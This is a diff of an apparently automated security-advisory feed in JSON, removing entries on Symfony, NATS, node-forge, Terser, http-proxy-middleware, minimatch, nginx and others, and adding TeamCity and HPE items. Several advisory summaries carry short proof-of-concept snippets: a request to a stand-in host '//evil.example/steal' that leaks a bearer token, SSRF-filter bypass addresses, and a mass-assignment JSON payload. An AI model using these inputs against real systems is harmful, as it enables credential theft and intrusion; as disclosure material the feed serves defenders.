-      "summary": "### Impact\n\nNameprep, part of IDNA2003, requires a label with a right-to-left character to have no left-to-right characters, and to start and end with a right-to-left character (Section 6 of RFC 3491 and Section 6 of RFC 3454). Without the rule, two strings with the same characters in a different order can display identically. `Addressable::IDNA.to_unicode` in the pure-Ruby IDNA implementation, and so `Addressable::URI#display_uri`, doesn't apply the rule, so it decodes labels that break it. The native implementation, which uses libidn, applies the rule and isn't affected.\n\nWhen a label is next to a right-to-left label, the bidirectional algorithm can display its digits or letters on the other side of the dot between them. A label that breaks the rule lets an attacker choose which side they end up on, so a host under a domain the attacker controls can display identically to a host under a different domain. `xn--1-3mcxl0f.23.example`, under `23.example`, is displayed as `1\u0634\u0631\u0643\u0629.23.example`, which in a left-to-right context renders the same as `\u0634\u0631\u0643\u0629.123.example`, a host under `123.example`.\n\nThe practical risk is limited. The _target_ host has to have a right-to-left label with digits next to the dot on either side of it, such as `123` in `\u0634\u0631\u0643\u0629.123.example`, and the attacker needs a domain whose name completes the target's, such as `23.example` for a host under `123.example`. A user has to trust the displayed host. The rule applies to each label separately, so even with it, two hosts made of valid labels can display identically, such as `\u0627\u0628.1.example` and `1.\u0627\u0628.example`.\n\n### Affected Versions\n\nThis vulnerability affects Addressable >= 2.0.0 when the pure-Ruby IDNA implementation is in use, which is when the `idn-ruby` gem isn't installed. It is fixed in 2.10.0, where the pure-Ruby `to_unicode` returns a label that breaks the rule unchanged, as libidn does.\n\n### Workarounds\n\n- Install libidn and the `idn-ruby` gem, so that Addressable uses the native IDNA implementatio",
-      "link": "https://github.com/advisories/GHSA-fccw-gx6q-mh6c",
-      "published": "2026-12-01T21:44:23Z",
-      "source": "GitHub Security Advisories",
+      "id": "https://blog.jetbrains.com/teamcity/2026/12/cve-2026-136858/",
+      "title": "Critical Security Issue Affecting TeamCity On-Premises (CVE-2026-136858): Update to 2026.1.7, 2026.2.3, or 2026.3 Now",
+      "summary": "Summary Details A critical security vulnerability has been identified in TeamCity On-Premises. If exploited, an unauthenticated attacker who can reach a TeamCity server over HTTP(S) could impersonate an existing authorized build agent, intercept builds and access their secrets, and tamper with build results and artifacts. The attacker does not need a TeamCity user account. All [\u2026]",
+      "link": "https://blog.jetbrains.com/teamcity/2026/12/cve-2026-136858/",
+      "published": "2026-12-02T16:25:43+00:00",
+      "source": "JetBrains Security Blog",
       "tags": [
-        "github",
-        "advisories",
-        "oss"
+        "ide",
+        "jetbrains",
+        "plugin"
       ],
       "cve_ids": [
-        "CVE-2026-141530"
+        "CVE-2026-136858"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -467,339 +617,18 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-123125",
-      "title": "Symfony: Ip Constraint public/private Modes Accept IPv4-Mapped and IPv4-Compatible IPv6 Addresses: SSRF Filter Bypass",
-      "summary": "### Description\n\n`Symfony\\Component\\Validator\\Constraints\\IpValidator` decides the public, private and reserved classification for the `Ip` constraint's filtered modes solely from PHP's `FILTER_FLAG_NO_PRIV_RANGE` and `FILTER_FLAG_NO_RES_RANGE` flags, with no second check.\n\nThose flags are an incomplete basis for this purpose, in two ways.\n\n**Whole ranges are covered by neither flag.** `100.64.0.0/10` (RFC 6598 shared address space, which is genuinely routed internal space), the TEST-NET ranges `192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`, and `198.18.0.0/15` (RFC 2544 benchmarking) are accepted by every mode, as is the entire IPv6 special-purpose family: 6to4 (`2002::/16`), Teredo (`2001::/32`), NAT64 (`64:ff9b::/96`, `64:ff9b:1::/48`), documentation (`2001:db8::/32`) and benchmarking (`2001:0002::/48`).\n\n**Classification is also spelling dependent for IPv6.** `::7f00:1` is accepted by every mode, while `::127.0.0.1`, the same 128 bits, is rejected by `NO_RES` from PHP 8.3 onward. PHP 8.3 added a reserved-range rule for `::ffff:0:0/96`, so `::ffff:127.0.0.1` is accepted on PHP 8.1 and 8.2 but rejected from 8.3, while the `::7f00:1` spelling and the `NO_PRIV` mode remain bypassed on every version up to 8.5.\n\nA developer using `#[Assert\\Ip(version: Ip::ALL_ONLY_PUBLIC)]` or `Ip::ALL_NO_PRIV` as an anti-internal-address guard is therefore bypassed. The strongest cases are IPv4-mapped addresses in `ALL_NO_PRIV` mode, and carrier-grade NAT space in the public-only modes. A mapped address connects to the RFC 1918 or loopback host it embeds. On PHP 8.3 and later, `ALL_ONLY_PUBLIC` rejects IPv4-mapped addresses. The IPv4-compatible spelling `::7f00:1` is misclassified on every version, but it does not connect to loopback on Linux:\n\n```php\n$validator->validate('::ffff:10.0.0.1', new Ip(version: Ip::ALL_NO_PRIV));  // 0 violations\n$validator->validate('2002:7f00:1::', new Ip(version: Ip::ALL_ONLY_PUBLIC));   // 0 violations\n$validator->validate('100.64.0.1', new Ip(ve",
-      "link": "https://github.com/advisories/GHSA-4qpf-57w4-m3wc",
-      "published": "2026-12-01T21:26:51Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-123125"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00207,
-      "epss_percentile": 0.11454,
-      "stack_match": [
-        "linux"
-      ]
-    },
-    {
-      "id": "CVE-2026-121971",
-      "title": "Symfony: ScopingHttpClient Sends the Credentials of Its Default Scope to Other Origins Through Network-Path References",
-      "summary": "### Description\n\n`ScopingHttpClient` applies the options of a scope, such as `auth_bearer`, `auth_basic`, `headers` or `local_cert`, to the URLs that match that scope only. A relative URL is resolved against the `base_uri` of the default scope, and the options of that scope were merged before the URL was resolved. A network-path reference such as `//evil.example/steal` carries its own host: it resolves to a URL outside of the base URI's origin, which no scope matches, yet it kept the merged options, so the request was sent to that host with the credentials of the default scope. The absolute spelling of the same URL, `https://evil.example/steal`, gets none of them.\n\n```php\n$client = ScopingHttpClient::forBaseUri(HttpClient::create(), 'https://api.example.com/', [\n    'auth_bearer' => 'secret',\n]);\n\n$client->request('GET', '//evil.example/steal'); // sent to evil.example with \"Authorization: Bearer secret\"\n```\n\nThis is how `HttpClient::createForBaseUri()` builds its client, and how the scoped clients configured with a `base_uri` under `framework.http_client.scoped_clients` are built. An application is exposed when an attacker controls the beginning of a URL passed to such a client, for example a path taken from user input or a URL taken from a remote API response. The same happened for another port or a user-info part on the same host, and when the resolved URL matched another scope, the credentials of the default scope were sent instead of that scope's own.\n\n### Resolution\n\nAfter resolving a relative URL against the base URI of the default scope, `ScopingHttpClient` now compares the scheme and authority of the result with those of the base URI, parsed the way the request is sent. When they differ, the options of the default scope are dropped and the URL is matched against the scopes as if it had been passed in its absolute form. Relative URLs that stay on the scheme and authority of the base URI keep the options, including those that resolve outside of its path.\n\nThe",
-      "link": "https://github.com/advisories/GHSA-gq53-v8w2-gjhj",
-      "published": "2026-12-01T21:25:28Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-121971"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00312,
-      "epss_percentile": 0.25994,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-122053",
-      "title": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects",
-      "summary": "### Description\n\n`ObjectNormalizer::isAllowedAttribute()` treats any attribute name containing `.` (and, from 6.4, `[`) as writable, and `setAttributeValue()` hands the name straight to `PropertyAccessor::setValue()`, which parses it as a property path and traverses into the nested object.\n\nA payload key such as `customer.admin` therefore writes to `$order->customer->admin`, bypassing the `#[Ignore]` metadata of the nested class. That metadata is only consulted when the nested object is denormalized in its own right, never when it is reached through a path. `#[Groups]` restrictions are not bypassed: the path is only accepted when no groups are passed in the context, and then groups restrict nothing.\n\nNo allowlist stands in the way. When the root class carries no `#[Ignore]` and no `#[Groups]`, `AbstractNormalizer::getAllowedAttributes()` returns `false` and every key in the payload is let through:\n\n```json\n{\"customer\": {\"name\": \"Mallory\"}, \"qty\": 1, \"customer.admin\": true}\n```\n\nThe first key denormalizes `customer` normally, honouring `#[Ignore]` on `admin`. The third key takes the path fast lane and sets `admin` anyway.\n\nApplications that bind untrusted input to objects are affected, including controllers using `#[MapRequestPayload]` or `#[MapQueryString]`, whose default normalizer is `ObjectNormalizer`. With `OBJECT_TO_POPULATE`, as used for partial updates, the traversal reaches an already hydrated entity graph and the modified field may be persisted.\n\nBecause `PropertyAccessor` resolves a path segment against public methods as well as properties, a segment matching a public method name invokes that method with the attacker's value.\n\nThe path support itself is deliberate: class metadata may declare an attribute whose name is a property path and expose it under a `serialized_name`. Only paths that no mapping ever declared are a problem.\n\n### Resolution\n\nA property path is accepted only when the class metadata declares an attribute of that exact name. Declared path",
-      "link": "https://github.com/advisories/GHSA-hqp2-7rr8-hf26",
-      "published": "2026-12-01T21:24:11Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-122053"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00327,
-      "epss_percentile": 0.27877,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-58250",
-      "title": "NATS Server: Denial of service via repeated pre-authentication leafnode INFO messages",
-      "summary": "### Background\n\nNATS.io is a high performance open source pub-sub distributed communication technology, built for the cloud, on-premise, IoT and edge computing.\n\nThe NATS Server supports leafnode connections between servers.\n\n### Problem Description\n\nAn unauthenticated peer with network access to a leafnode listener with compression enabled could crash the server during the pre-authentication leafnode handshake.\n\nThe issue occurs after repeated leafnode `INFO` protocol messages before a leafnode connection had completed authentication and account setup. Certain state expected later in the handshake could be nil and then later dereferenced, causing a process panic.\n\n### Affected Versions\n\nVersions v2.12.7, v2.11.16 and below are vulnerable. The issue is fixed in v2.12.8 and v2.11.17.\n\n### Workarounds\n\nDisabling leafnode compression can mitigate the issue until fixed versions are deployed.\n\n### Resources\n\n * GHSA advisory: <https://github.com/nats-io/nats-server/security/advisories/GHSA-3g5q-cfh2-cq67>\n * Credit: Koda Reef",
-      "link": "https://github.com/advisories/GHSA-3g5q-cfh2-cq67",
-      "published": "2026-12-01T21:20:07Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-58250"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00505,
-      "epss_percentile": 0.44722,
-      "stack_match": []
-    },
-    {
-      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "title": "Vulnerabilities in nginx Affecting Cisco Products: November 2026",
-      "summary": "On November 18, 2026, nginx announced the availability of a fix for multiple critical vulnerabilities in nginx that could lead to remote code execution. These vulnerabilities affect nginx releases 1.9.5 through 1.31.8 and is fixed in releases 1.31.9 (mainline) and 1.30.7 (stable). These vulnerabilities were identified by the following CVEs: CVE-2026-113425: NGINX ngx_mail_proxy_module vulnerability CVE-2026-121810: NGINX ngx_http_v3_module vulnerability CVE-2026-123007: NGINX ngx_http_v2_module vulnerability CVE-2026-123633: NGINX ngx_http_v2_module vulnerability CVE-2026-123634: NGINX resolver vulnerability For more information, see the nginx Security Advisories . This advisory will be updated as additional information becomes available. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s Security Impact Rating: High CVE: CVE-2026-113425,CVE-2026-121810,CVE-2026-123007,CVE-2026-123633,CVE-2026-123634",
-      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "published": "2026-12-01T19:55:40+00:00",
-      "source": "Cisco Security Advisories (PSIRT)",
-      "tags": [
-        "network",
-        "cisco",
-        "psirt",
-        "advisory"
-      ],
-      "cve_ids": [
-        "CVE-2026-113425",
-        "CVE-2026-121810",
-        "CVE-2026-123007",
-        "CVE-2026-123633",
-        "CVE-2026-123634"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.46134,
-      "epss_percentile": 0.98836,
-      "stack_match": [
-        "nginx"
-      ]
-    },
-    {
-      "id": "CVE-2026-140014",
-      "title": "cookie: Private cookie nonces can repeat in processes that fork",
-      "summary": "## Who is affected\n\nOnly applications that call `fork()` and then add private (encrypted) cookies on the thread that forked, in more than one of the resulting processes. This is an uncommon way to deploy a Rust web application. In particular:\n\n * **Rocket is not affected.**\n * **axum is not affected as normally run.** It is affected only when an application forks worker processes itself and runs each on a current-thread runtime. See \"Rocket and axum\" below.\n * Applications that never fork are not affected. This includes all applications on Windows.\n * Signed cookies (`SignedJar`) are not affected.\n\nThe exact conditions are listed under \"Conditions\" below.\n\n## Description\n\nPrivate cookies are sealed with AES-256-GCM using a random 96-bit nonce. Affected versions drew the nonce from `rand`'s thread-local generator, `rand::thread_rng()`. That generator hands out bytes from an internal buffer and only notices that the process has forked when the buffer is refilled. A process that forks therefore continues, in both the parent and the child, from the same buffered bytes, and the private cookies sealed first on each side of the fork use the same nonces.\n\n## Impact\n\nReusing a nonce under the same key breaks AES-GCM. From two private cookies that share a nonce, an attacker can:\n\n * recover the XOR of the two plaintexts, and thus either plaintext if the other is known, and\n * recover the GHASH authentication key and forge private cookies, with a name and value of their choosing, that the application accepts as authentic.\n\nThe nonce is the first 12 bytes of a private cookie's (base64-decoded) value, so a repeated nonce is visible to anyone who holds two such cookies.\n\nExploitation requires the uncommon deployment described above, and only the first private cookies added after a fork are affected: at most 21 per process. An attacker must obtain two of them, from two different processes.\n\n## Conditions\n\nAll of the following must hold:\n\n 1. The target is a Unix-like system and th",
-      "link": "https://github.com/advisories/GHSA-8wcq-xq25-7fhm",
-      "published": "2026-12-01T19:00:12Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140014"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00435,
-      "epss_percentile": 0.39542,
-      "stack_match": [
-        "windows"
-      ]
-    },
-    {
-      "id": "CVE-2026-140099",
-      "title": "Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus",
-      "summary": "### Summary\n\n`pki.privateKeyFromPem()` and `pki.privateKeyFromAsn1()` ignore the RSAPrivateKey version and the otherPrimeInfos field, so a multi-prime RSA key is read with only its first two primes. Signatures made with such a key are invalid, and each one reveals a factor of the modulus to anyone who sees it. Fixed in node-forge 1.4.4.\n\n### Details\n\nRFC 8017 (A.1.2) allows RSA private keys with more than two primes: version 1, with the extra primes in `otherPrimeInfos`. node-forge only supports two-prime keys, but `pki.privateKeyFromAsn1()` in `lib/rsa.js` (used by `pki.privateKeyFromPem()`, PKCS#8 and PKCS#12 key parsing) never checked the version, and ASN.1 validation ignores the extra field. A multi-prime key is therefore read as if it were a two-prime key with modulus n, primes p and q, and the CRT values for p and q.\n\nforge's private-key operation uses the CRT with p and q, so its result is correct modulo p*q but not modulo the remaining primes. For a signature s made this way, s^e equals the encoded message modulo p*q but not modulo n, so gcd(s^e - EM, n) = p*q, where EM is the PKCS#1 encoding of the signed message, which a verifier can compute. One signature therefore splits n into p*q and the product of the other primes. For a three-prime key (the usual case; OpenSSL with `rsa_keygen_primes:3`) this reveals the third prime and leaves a two-prime modulus of about two thirds of the size: for a 2048-bit key, a 1366-bit RSA modulus instead of 2048 bits.\n\nDecryption with such a key fails, and the signatures don't verify, so applications that use a multi-prime key with forge see errors immediately. Keys generated by forge, by OpenSSL by default, by Node.js and by most other tools are two-prime and not affected.\n\nThe fix rejects RSAPrivateKeys with a version other than 0 or with otherPrimeInfos (\"Only two-prime RSAPrivateKey version 0 is supported.\"). This also rejects two-prime keys with an invalid version, as reported in https://github.com/digitalbazaar/forge/is",
-      "link": "https://github.com/advisories/GHSA-w73w-hhm4-q25p",
-      "published": "2026-12-01T18:42:05Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140099"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00281,
-      "epss_percentile": 0.22088,
-      "stack_match": [
-        "node.js"
-      ]
-    },
-    {
-      "id": "CVE-2026-140012",
-      "title": "Terser: Input sourcemap sourcesContent leaks, revealing input source code",
-      "summary": "### Impact\n\nLeakage of user source code, which may include comments, constants with secret tokens, etc.\n\nWhen using Terser with an input sourcemap (sourceMap.content), and this input sourcemap has original source information (`sourcesContent`), Terser leaks this `sourcesContent` into the output, even when the user specified `includeSources: false` to opt-out.\n\n### Details\n\nTo help developers debug their JS applications, Terser's minify function reads and produces [source maps](https://developer.mozilla.org/en-US/docs/Glossary/Source_map).\n\nTo minify a JS file that has a corresponding source map, and generate a source map in turn, we call Terser's minify function like so:\n\n```js\nconst out = await minify(INPUTFILE, {\n    sourceMap: {\n        content: INPUTMAP,\n    },\n});\nout.map // output source map\n```\n\nSource maps may contain the content of files, in their `sourcesContent` property. Files which may include secrets.\n \nTerser shouldn't include `sourcesContent` by default, unless we pass `includeSources: true` under `sourceMap` options.\n\nBut it does include the `sourcesContent` of  the INPUTMAP even if `includeSources: false`, which is the leak we're discussing.\n\n### Patches\n\nThe problem will be patched in version `5.51.3`, and `4.8.2`.\n\n### Workarounds\n\nDo not use an input sourcemap (`sourceMap.content` option).",
-      "link": "https://github.com/advisories/GHSA-6jpm-p5cq-9q44",
-      "published": "2026-12-01T18:35:11Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140012"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00449,
-      "epss_percentile": 0.40752,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-140103",
-      "title": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival",
-      "summary": "### Summary\n\n`fixRequestBody` treats `req.readableLength === 0` as proof that a body parser consumed the request body. The same value is observed before any body byte has arrived. An unauthenticated client can therefore send the request headers first, wait one event-loop turn, and then send a body containing a complete second HTTP request.\n\nWhen a body-parser 1.x parser declined the declared media type, it has already assigned a truthy `req.body` but has not consumed the stream. `fixRequestBody` serializes that empty body, changes the upstream `Content-Length`, and writes it. `httpxy` subsequently pipes the still-live request stream into the same upstream request. The backend consumes the synthesized body at the declared length and parses the attacker's withheld bytes as a second request on the persistent connection.\n\nThat second request bypasses the gateway's route filter, explicit `/admin` denial, and trusted-header normalization. On the default 4.2.0 upstream pool, a following request can also receive the smuggled request's response. The PoC below uses no attacker credential: a public `/api/thing` request produces a backend `/admin/secret` request carrying the attacker-selected internal identity header, and an attacker-controlled follow-up receives `SECRET_ADMIN_ONLY`.\n\n### Details\n\nThe vulnerable guard is in [`src/handlers/fix-request-body.ts:30-39`](https://github.com/chimurai/http-proxy-middleware/blob/1c8255248e619ec01fd20e6eb1f660f7a1e38221/src/handlers/fix-request-body.ts#L30-L39):\n\n```ts\n// skip fixRequestBody() when req.readableLength not 0 (bodyParser failure)\nif (req.readableLength !== 0) {\n  return;\n}\n\nconst requestBody = req.body;\n\nif (!requestBody) {\n  return;\n}\n```\n\n`readableLength` reports bytes currently buffered in the readable queue. It is zero both after a parser drains the stream and before the client sends the body. The client controls which state applies by controlling body arrival.\n\nWith body-parser 1.20.3, [`json()` assigns `req.body = req",
-      "link": "https://github.com/advisories/GHSA-vp89-2qrg-8fwc",
-      "published": "2026-12-01T18:15:48Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140103"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00513,
-      "epss_percentile": 0.45237,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-140006",
-      "title": "minimatch: minimatch.escape() output matches more or less than the literal input",
-      "summary": "### Summary\n\n`minimatch.escape()` is documented to \"Escape all magic characters in a glob pattern, so that it will only ever match literal strings.\" (README, section `minimatch.escape(pattern, options = {})`). In minimatch 11.0.5 (latest release; `main` is at the `v11.0.5` tag, commit `ea0a4a6`) four classes of input break that contract:\n\n1. A leading `!` is left unescaped. `escape('!secret.txt')` returns `'!secret.txt'`, which is a negated pattern. It matches every path except `secret.txt`, for example `passwd`. This holds in POSIX mode and in `windowsPathsNoEscape` mode.\n2. A leading `#` is left unescaped. `escape('#notes.md')` returns `'#notes.md'`, which is a comment pattern. It matches nothing, including `#notes.md`. This holds in both modes.\n3. An escaped backslash does not survive brace expansion. For the user text `x\\*` (x, backslash, star), `escape()` returns `x\\\\\\*`. Alone, that pattern matches only the literal. When the pattern also contains a brace group, brace-expansion turns `\\\\` back into a single `\\`, so the `*` becomes a live wildcard. The brace group can come from the caller (`escape(u) + '.{js,ts}'`) or, with default options, from the user text itself (`escape('x\\\\*{,}')`).\n4. With `{ windowsPathsNoEscape: true, magicalBraces: true }`, `escape('x{a,b}')` returns `x[{]a,b[}]`. Brace-expansion does not know `[...]` classes and expands it to `x[]a]` and `x[b[]`. The pattern matches `xa` and does not match `x{a,b}`.\n\nThe README documents negation and comments for patterns in general (README lines 484-493). The `escape()` section does not mention them, and its contract (\"only ever match literal strings\") is what callers rely on. The README warns that building a matcher from untrusted user patterns is unsafe. `escape()` is the documented way to make text match only as a literal (README.md:213-214), which is how callers embed untrusted text. These cases are inside that boundary. Behaviors 1 and 3 widen a match (fail open for an allowlist). Behavior 2 emp",
-      "link": "https://github.com/advisories/GHSA-c859-jr93-m5j4",
-      "published": "2026-12-01T18:06:47Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140006"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00287,
-      "epss_percentile": 0.22798,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-63194",
-      "title": "Bahmni-Core: Path traversal enables arbitrary file write via admin CSV import",
-      "summary": "### Impact\nInsufficient validation of input paths during the admin CSV import process allows for potential arbitrary file write.\n\n### Patches\nPatches should be applied to bahmnicore-omod versions 0.93 and above.\n\n### Workarounds\n1. On the ingress-controller or proxy block/restrict access to /openmrs/ws/rest/v1/bahmnicore/admin/upload/* onto trusted IP addresses. \n2. Until application of the patched version, remove access to Bahmni frontend \"Admin Page\" and also review list of user access, although the backend API is still exposed. \n3. Audit Access: Review and restrict access to the Admin CSV import to only essential personnel. \n4. Monitor Logs: Closely monitor system and application logs for unusual activity, particularly around data-access and file-upload endpoints.",
-      "link": "https://github.com/advisories/GHSA-pmw7-2mfv-4592",
-      "published": "2026-12-01T17:30:00Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-63194"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00488,
-      "epss_percentile": 0.43644,
-      "stack_match": []
-    },
-    {
-      "id": "https://thehackernews.com/2026/12/google-and-anthropic-ai-found-18-year.html",
-      "title": "Google and Anthropic AI Found an 18-Year-Old UEFI Flaw That Can Bypass Secure Boot",
-      "summary": "AI models at Google and Anthropic independently found a critical flaw in EDK II's network-boot code months before its October disclosure, the two companies said in accounts published last week and on Monday.\n\nThe 18-year-old bug, tracked as CVE-2026-97631, allows an attacker who can reach a machine over the network while it boots to run code on it before the operating system loads. In lab",
-      "link": "https://thehackernews.com/2026/12/google-and-anthropic-ai-found-18-year.html",
-      "published": "2026-12-01T16:31:45+00:00",
+      "id": "https://thehackernews.com/2026/12/hpe-patches-two-100-rated-flaws-that.html",
+      "title": "HPE Patches Two 10.0-Rated Flaws That Could Allow Full Appliance Takeover and Data Access",
+      "summary": "Hewlett Packard Enterprise (HPE) has shipped security updates for two maximum-severity security flaws in Networking Central On-Premises (COP) that, if successfully exploited, could allow an attacker to seize control of affected devices and access sensitive information.\n\nThe vulnerabilities are listed below -\n\n\n  CVE-2026-137285 (CVSS score: 10.0) - A hard-coded credentials vulnerability that",
+      "link": "https://thehackernews.com/2026/12/hpe-patches-two-100-rated-flaws-that.html",
+      "published": "2026-12-02T14:57:04+00:00",
       "source": "The Hacker News Security",
       "tags": [
         "news",
         "zeroday"
       ],
       "cve_ids": [
-        "CVE-2026-97631"
+        "CVE-2026-137285"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -810,37 +639,8 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.01418,
-      "epss_percentile": 0.73586,
-      "stack_match": []
-    },
-    {
-      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-phpaftershell-nov-2026-kT9pL4Xe?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20PHP%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "title": "Vulnerability in PHP Affecting Cisco Products: November 2026",
-      "summary": "On November 19, 2026, the PHP Foundation announced the availability of security fixes that address a critical vulnerability that could lead to remote code execution. This vulnerability is identified by CVE-2026-126714. For information about this vulnerability, see the advisory GHSA-fm2m-fjf5-v3cp . This vulnerability is being referenced as phpAfterShell . For information about Splunk products and offerings, see Vulnerabilities in PHP affecting Splunk Products - November 2026 . This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-phpaftershell-nov-2026-kT9pL4Xe Security Impact Rating: Critical CVE: CVE-2026-126714",
-      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-phpaftershell-nov-2026-kT9pL4Xe?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20PHP%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "published": "2026-12-01T16:11:16+00:00",
-      "source": "Cisco Security Advisories (PSIRT)",
-      "tags": [
-        "network",
-        "cisco",
-        "psirt",
-        "advisory"
-      ],
-      "cve_ids": [
-        "CVE-2026-126714"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.316,
-      "epss_percentile": 0.98322,
+      "epss": 0.00607,
+      "epss_percentile": 0.50438,
       "stack_match": []
     }
   ]
